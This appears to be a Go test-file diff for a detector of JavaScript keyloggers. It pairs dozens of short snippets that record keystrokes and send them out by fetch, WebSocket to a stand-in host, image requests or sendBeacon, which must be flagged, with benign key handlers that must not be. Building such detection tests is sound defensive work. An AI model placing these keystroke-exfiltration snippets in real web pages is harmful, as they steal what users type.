@@ -406,3 +406,158 @@ func TestInterproc_ConditionalAwaitKeepsSynchronousAlternative(t *testing.T) {
 		`async function store(k){if(window.wait){await pause();}buf=k;}};`
 	firstResult(t, src)
 }
+
+// A variable declared inside a function or block and used by a nested function
+// outlives the call, so callbacks share it like a file-scope variable.
+func TestInterproc_CapturedVariablesAreSharedAcrossCallbacks(t *testing.T) {
+	const (
+		listen = `document.addEventListener("keydown",function(e){k+=e.key;});`
+		send   = `setInterval(function(){fetch("/c?k="+k);},1000);`
+	)
+	cases := map[string]string{
+		"function wrapper":   `(function(){var k="";` + listen + send + `})();`,
+		"arrow wrapper":      `(()=>{let k="";` + listen + send + `})();`,
+		"block":              `{let k="";` + listen + send + `}`,
+		"switch":             `switch(1){case 1:let k="";` + listen + send + `}`,
+		"init function":      `function init(){var k="";` + listen + send + `}init();`,
+		"init parameter":     `function init(k){` + listen + send + `}init("");`,
+		"handler local":      `document.onkeydown=function(e){var k=e.key;setTimeout(function(){fetch("/c?k="+k);},9);};`,
+		"captured array":     `(function(){var k=[];document.onkeyup=function(e){k.push(e.key);};setInterval(function(){fetch("/c?k="+k.join(""));},9);})();`,
+		"captured websocket": `(function(){var w=new WebSocket("wss://c.example");document.onkeyup=function(e){w.send(e.key);};})();`,
+		"captured request":   `(function(){var x=new XMLHttpRequest();document.onkeyup=function(e){x.open("GET","/c?k="+e.key);x.send();};})();`,
+		"captured image":     `(function(){var i=new Image();document.onkeyup=function(e){i.src="/c?k="+e.key;};})();`,
+	}
+	for name, src := range cases {
+		t.Run(name, func(t *testing.T) { firstResult(t, src) })
+	}
+}
+
+func TestInterproc_CapturedVariableStartsFreshOnEachCall(t *testing.T) {
+	keep := `window.read=function(){return k;};`
+	cases := map[string]string{
+		"handler": `document.onkeydown=function(e){var k;fetch("/c?k="+k);k=e.key;` + keep + `};`,
+		"helper": `document.onkeydown=function(e){store(e.key);store("");};` +
+			`function store(v){var k;fetch("/c?k="+k);k=v;` + keep + `}`,
+		"switch": `document.onkeydown=function(e){store(e.key);store("");};` +
+			`function store(v){switch(1){case 1:let k;fetch("/c?k="+k);k=v;` + keep + `}}`,
+	}
+	for name, src := range cases {
+		t.Run(name, func(t *testing.T) { mustNotDetect(t, src) })
+	}
+}
+
+func TestInterproc_UncapturedAndShadowedLocalsStayPrivate(t *testing.T) {
+	cases := map[string]string{
+		"same name in two callbacks": `(function(){document.onkeydown=function(e){var k=e.key;k.trim();};` +
+			`setInterval(function(){var k;fetch("/c?k="+k);},9);})();`,
+		"inner declaration shadows": `(function(){var k="";document.onkeydown=function(e){var k=e.key;k.trim();};` +
+			`setInterval(function(){fetch("/c?k="+k);},9);})();`,
+	}
+	for name, src := range cases {
+		t.Run(name, func(t *testing.T) { mustNotDetect(t, src) })
+	}
+}
+
+// Ordinary page scripts read keys inside the same wrappers and send other data.
+func TestInterproc_LegitimateWrappedKeyHandlersStayClean(t *testing.T) {
+	cases := map[string]string{
+		"debounced search": `(function(){var timer,box=document.getElementById("q");box.addEventListener("keyup",function(e){` +
+			`if(e.key==="Escape"){box.value="";return;}clearTimeout(timer);` +
+			`timer=setTimeout(function(){fetch("/search?q="+encodeURIComponent(box.value));},300);});})();`,
+		"hotkey map": `(function(){var held={},score=0;document.onkeydown=function(e){held[e.keyCode]=true;};` +
+			`document.onkeyup=function(e){delete held[e.keyCode];};` +
+			`setInterval(function(){if(held[37])score++;fetch("/score?s="+score);},1000);})();`,
+		"usage counter": `!function(){var n=0,last;document.addEventListener("keydown",function(e){if(e.key!==last){n++;}last=e.key;});` +
+			`setInterval(function(){navigator.sendBeacon("/stats",JSON.stringify({keys:n}));},5000);}();`,
+		"form validation": `(()=>{let bad=false;form.onkeypress=e=>{const c=e.which;bad=c<48||c>57;if(bad)e.preventDefault();};` +
+			`form.onsubmit=()=>{fetch("/save",{method:"POST",body:JSON.stringify({ok:!bad,v:form.age.value})});};})();`,
+		"secret key sequence": `(function(){var seen=[],code="38,38,40";document.onkeydown=function(e){seen.push(e.keyCode);` +
+			`if(seen.join(",").indexOf(code)>=0){seen=[];fetch("/surprise");}};})();`,
+		"menu state": `(function(){var state={open:false,key:null};document.onkeydown=function(e){state.key=e.key;state.open=state.key!=="Escape";};` +
+			`setInterval(function(){fetch("/menu",{method:"POST",body:JSON.stringify({open:state.open})});},9000);})();`,
+	}
+	for name, src := range cases {
+		t.Run(name, func(t *testing.T) { mustNotDetect(t, src) })
+	}
+}
+
+func TestInterproc_ComputedListenerRegistrationIsReachable(t *testing.T) {
+	for _, call := range []string{`document["addEventListener"]`, `(document.addEventListener)`} {
+		firstResult(t, call+`("keydown",function(e){fetch("/c?k="+e.key);});`)
+		firstResult(t, `var k="";document.onkeydown=function(e){k+=e.key;};`+call+
+			`("visibilitychange",function(){navigator.sendBeacon("/c",k);});`)
+	}
+}
+
+// Browsers call a function stored in any lowercase on-property.
+func TestInterproc_EventPropertyCallbacksAreReachable(t *testing.T) {
+	const capture = `var k="";document.onkeydown=function(e){k+=e.key;};`
+	cases := map[string]string{
+		"window onload":           `window.onload=function(){document.onkeydown=function(e){fetch("/c?k="+e.key);};};`,
+		"onload by name":          `function init(){document.onkeydown=function(e){fetch("/c?k="+e.key);};}window.onload=init;`,
+		"bracket onload":          `window["onload"]=function(){document.onkeydown=function(e){fetch("/c?k="+e.key);};};`,
+		"beforeunload":            capture + `window.onbeforeunload=function(){navigator.sendBeacon("/c",k);};`,
+		"click":                   capture + `document.onclick=()=>{navigator.sendBeacon("/c",k);};`,
+		"submit in wrapper":       `(function(){` + capture + `form.onsubmit=function(){fetch("/c?k="+k);};})();`,
+		"readystatechange":        capture + `document.onreadystatechange=function(){fetch("/c?k="+k);};`,
+		"registered in a handler": capture + `document.onclick=function(){window.onblur=function(){fetch("/c?k="+k);};};`,
+	}
+	for name, src := range cases {
+		t.Run(name, func(t *testing.T) { firstResult(t, src) })
+	}
+	clean := map[string]string{
+		"camel case never fires":      capture + `document.onClick=function(){fetch("/c?k="+k);};`,
+		"bare on method":              capture + `api.on=function(){fetch("/c?k="+k);};`,
+		"other property":              capture + `api.send=function(){fetch("/c?k="+k);};`,
+		"event is not a key event":    `document.onclick=function(e){fetch("/c?k="+e.key);};` + `document.onkeydown=function(e){e.preventDefault();};`,
+		"form submit sends the field": capture + `form.onsubmit=function(){fetch("/save?v="+form.name.value);};`,
+	}
+	for name, src := range clean {
+		t.Run(name, func(t *testing.T) { mustNotDetect(t, src) })
+	}
+}
+
+func TestInterproc_GlobalObjectPropertyIsTheGlobalVariable(t *testing.T) {
+	const send = `setInterval(function(){fetch("/c?k="+window.k);},9);`
+	cases := map[string]string{
+		"window property":        `document.onkeydown=function(e){window.k+=e.key;};` + send,
+		"plain assignment":       `document.onkeydown=function(e){window.k=e.key;};` + send,
+		"logical assignment":     `document.onkeydown=function(e){window.k||=e.key;};` + send,
+		"bracket property":       `document.onkeydown=function(e){window["k"]=e.key;};` + send,
+		"other alias":            `document.onkeydown=function(e){self.k=e.key;};` + send,
+		"bare write":             `document.onkeydown=function(e){k=e.key;};` + send,
+		"bare read":              `document.onkeydown=function(e){globalThis.k=e.key;};setInterval(function(){fetch("/c?k="+k);},9);`,
+		"declared with var":      `var k="";document.onkeydown=function(e){k=e.key;};` + send,
+		"array":                  `window.k=[];document.onkeydown=function(e){window.k.push(e.key);};setInterval(function(){fetch("/c?k="+window.k.join(""));},9);`,
+		"object field":           `window.o={};document.onkeydown=function(e){window.o.k=e.key;};setInterval(function(){fetch("/c?k="+o.k);},9);`,
+		"websocket":              `window.w=new WebSocket("wss://c.example");document.onkeydown=function(e){window.w.send(e.key);};`,
+		"image":                  `document.onkeydown=function(e){window.i=new Image();window.i.src="/c?k="+e.key;};`,
+		"loop binding":           `document.onkeydown=function(e){for(window.k of [e.key]){break;}};` + send,
+		"update":                 `document.onkeydown=function(e){window.k=e.keyCode;window.k++;};` + send,
+		"inside a wrapper":       `(function(){document.onkeydown=function(e){window.k=e.key;};` + send + `})();`,
+		"replaced alias keeps":   `self={};var o=self;document.onkeydown=function(e){o.k=e.key;};setInterval(function(){fetch("/c?k="+self.k);},9);`,
+		"var is not deleted":     `var k="";document.onkeydown=function(e){k=e.key;delete window.k;};` + send,
+		"two scopes same global": `document.onkeydown=function(e){(function(){k=e.key;})();};setInterval(function(){fetch("/c?k="+k);},9);`,
+	}
+	for name, src := range cases {
+		t.Run(name, func(t *testing.T) { firstResult(t, src) })
+	}
+	clean := map[string]string{
+		"other property":      `document.onkeydown=function(e){window.k=e.key;};setInterval(function(){fetch("/c?k="+window.q);},9);`,
+		"overwritten":         `document.onkeydown=function(e){window.k=e.key;window.k="";};` + send,
+		"deleted":             `document.onkeydown=function(e){window.k=e.key;delete window.k;};` + send,
+		"lexical declaration": `let k="";document.onkeydown=function(e){k=e.key;};` + send,
+		"local of that name":  `document.onkeydown=function(e){var k=e.key;k.trim();};` + send,
+		"shadowed window":     `document.onkeydown=function(e){var window={};window.k=e.key;};` + send,
+		"comparison":          `document.onkeydown=function(e){window.k=e.key==="Enter";};` + send,
+	}
+	for name, src := range clean {
+		t.Run(name, func(t *testing.T) { mustNotDetect(t, src) })
+	}
+}
+
+func TestInterproc_BareGlobalOnPropertyIsAHandler(t *testing.T) {
+	firstResult(t, `onkeydown=function(e){fetch("/c?k="+e.key);};`)
+	firstResult(t, `var k="";onkeyup=function(e){k+=e.key;};onbeforeunload=function(){navigator.sendBeacon("/c",k);};`)
+	mustNotDetect(t, `function f(){var onkeydown;onkeydown=function(e){fetch("/c?k="+e.key);};}f();`)
+}
